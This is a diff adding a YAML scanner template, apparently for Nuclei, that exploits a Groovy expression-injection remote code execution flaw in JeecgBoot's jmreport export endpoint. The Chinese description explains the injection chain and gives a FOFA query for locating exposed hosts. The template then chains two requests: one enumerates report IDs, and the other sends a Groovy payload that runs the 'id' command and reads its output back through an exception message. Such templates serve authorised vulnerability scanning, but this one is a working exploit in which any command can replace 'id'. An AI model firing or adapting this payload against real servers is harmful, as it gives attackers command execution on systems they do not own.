@@ -1,0 +1,68 @@
+id: jeecgboot-jmreport-autoexport-rce-XVE-2026-53510
+
+info:
+  name: JeecgBoot jmreport auto/export Groovy RCE (XVE-2026-53510)
+  author: Tjpan
+  severity: critical
+  description: |
+    JeecgBoot 积木报表导出接口 POST /jeecg-boot/jmreport/auto/export 存在远程代码执行漏洞。
+    导出 PDF 时 reportParams[].params 的值会被传入表达式引擎处理；值以 "=" 开头时交由 Aviator
+    执行，而 classpath 上的 groovy.util.Eval.me 可进一步执行 Groovy 代码并拉起操作系统进程。
+    本模板以 id 命令作为验证载荷，其输出经抛出的 RuntimeException 异常信息回显，
+    响应中出现 uid= / gid= 即证明命令已在目标主机执行。
+
+    复现为两步链式：
+      step1  GET  /jeecg-boot/jmreport/excelQueryByTemplate -> 枚举报表 id (rid)
+      step2  POST /jeecg-boot/jmreport/auto/export -> Groovy 载荷执行 id 并回显结果
+    命中后查看原始响应体，uid=/gid= 开头的整段即为 id 命令输出（可判断执行用户与权限）。
+    影响版本: 当前所有版本。FOFA: app="JeecgBoot-企业级低代码平台"
+  classification:
+    cwe-id: CWE-94
+  tags: jeecgboot,rce,groovy,jmreport,xve-2026-53510
+
+http:
+  - raw:
+      # step1: 枚举报表 id
+      - |
+        GET /jeecg-boot/jmreport/excelQueryByTemplate?name=&pageNo=1&pageSize=10 HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        Accept-Encoding: identity
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36
+      # step2: 执行 id 命令，输出经异常信息回显
+      - |
+        @timeout: 30s
+        POST /jeecg-boot/jmreport/auto/export HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+        Accept-Encoding: identity
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36
+
+        {"reportParams":[{"id":"{{rid}}","params":{"x":"=use groovy.util.Eval; Eval.me('throw new RuntimeException(\"id\".execute().text)')"},"exportType":"pdf"}]}
+
+    extractors:
+      # step1 结果：报表 id
+      - type: regex
+        name: rid
+        internal: true
+        group: 1
+        regex:
+          - '"id":"([0-9]{10,})"'
+      # step2 证据：提取 id 命令回显，证明命令已执行
+      - type: regex
+        name: cmd
+        regex:
+          - 'uid=[0-9]+\([^)\n]{0,40}\)\s*gid=[0-9]+\([^)\n]{0,40}\)'
+
+    matchers-condition: and
+    matchers:
+      # uid= 与 gid= 同时出现即为 id 命令的完整输出
+      - type: word
+        part: body
+        words:
+          - "uid="
+      - type: word
+        part: body
+        words:
+          - "gid="
